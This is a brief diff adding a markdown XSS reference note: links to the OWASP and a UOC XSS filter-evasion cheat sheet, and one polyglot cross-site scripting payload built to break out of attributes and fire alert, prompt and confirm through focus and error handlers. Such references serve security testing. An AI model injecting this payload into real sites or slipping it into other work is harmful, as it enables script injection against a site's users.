@@ -1,0 +1,6 @@
+# Cheat Sheet
+https://owasp.org/www-community/xss-filter-evasion-cheatsheet
+http://seguretat.wiki.uoc.edu/index.php/XSS_Cheat_Sheet
+
+# Others 
+`0\"autofocus/onfocus=alert(1)--><video/poster/onerror=prompt(2)>"-confirm(3)-"`
